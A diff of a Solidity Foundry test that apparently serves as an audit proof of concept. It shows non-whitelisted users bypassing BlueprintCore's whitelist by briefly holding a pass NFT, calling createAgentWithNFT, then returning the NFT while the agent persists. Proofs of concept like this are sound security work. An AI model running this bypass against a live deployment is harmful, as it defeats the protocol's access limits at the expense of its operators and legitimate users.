@@ -7,44 +7,53 @@ contract Exploit_201_L11_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
+        // setup: NFT pass contract used for agent creation
         MockERC721 nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
 
-        address attacker = address(0xBEEF);
-        uint256 tokenId = type(uint256).max;
+        address victim = vm.addr(0xB0B); // legitimate NFT holder / whitelisted-style user
+        address attacker = vm.addr(0xAB1DE); // non-whitelisted attacker
+        uint256 tokenId = 1;
+
+        // victim holds a pass NFT
+        nft.mint(victim, tokenId);
+
+        _victim(victim);
+        _attacker(attacker);
+
+        // attacker only temporarily holds an NFT (flash-loan / borrow style):
+        // the mock cannot transfer, so the "lender" mints the pass to the attacker for this block
         nft.mint(attacker, tokenId);
+        assertEq(nft.ownerOf(tokenId), attacker, "attacker should temporarily hold NFT");
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
+        // attacker is NOT whitelisted
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 0, "attacker should not be whitelisted");
 
-        // Sanity: the whitelist-gated entry reverts for the non-whitelisted attacker.
-        bytes memory wlData = abi.encodeWithSignature(
-            "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
-            keccak256("wl-project"),
-            "base64Proposal",
-            address(0),
-            "https://app.crestal.network",
-            tokenId
+        // forbidden action: non-whitelisted user creates an agent via createAgentWithNFT
+        bytes memory data = abi.encodeCall(
+            BlueprintCore.createAgentWithNFT,
+            (projectId, "cHJvcG9zYWw=", dummyAddress, "app.crestal.network", tokenId)
         );
-        vm.prank(attacker);
-        (bool wlOk,) = address(blueprint).call(wlData);
-        assertFalse(wlOk, "whitelist path should revert for non-whitelisted user");
+        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        assertTrue(ok, "bypass failed: non-whitelisted user could not create agent");
 
-        // Bypass: createAgentWithNFT has no whitelist check.
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            keccak256("bypass-project"),
-            "base64Proposal",
-            address(0),
-            "https://app.crestal.network",
-            tokenId
+        // recompute the requestID the same way the protocol does
+        bytes32 reqID = keccak256(
+            abi.encodePacked(block.timestamp, attacker, "cHJvcG9zYWw=", block.chainid, projectId, uint256(0))
         );
-        vm.prank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgentWithNFT", address(blueprint), data);
-        assertTrue(ok, "bypass failed");
 
-        // Harmful effect: agent created and NFT consumed for a non-whitelisted user.
-        assertEq(uint256(blueprint.nftTokenIdMap(tokenId)), 2, "NFT not marked Pickup");
-        bytes32 reqId = blueprint.getLatestDeploymentRequestID(attacker);
-        assertTrue(reqId != bytes32(0), "no deployment request created for attacker");
+        // agent/deployment was actually created for the attacker
+        (uint8 status, address worker) = blueprint.requestDeploymentStatus(reqID);
+        assertGt(uint256(status), 0, "no deployment request created for attacker");
+        assertEq(uint256(blueprint.nftTokenIdMap(tokenId)), 2, "NFT not marked as used"); // Status.Pickup
+
+        // whitelist accounting untouched: one-agent-per-whitelisted-user limit bypassed
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 0, "whitelist status should still be Init");
+
+        // attacker gives the NFT back (ownership leaves the attacker), agent persists
+        nft.mint(victim, tokenId);
+        assertEq(nft.ownerOf(tokenId), victim, "NFT returned to holder");
+        (uint8 statusAfter,) = blueprint.requestDeploymentStatus(reqID);
+        assertGt(uint256(statusAfter), 0, "agent should persist after temporary NFT ownership ends");
     }
 }
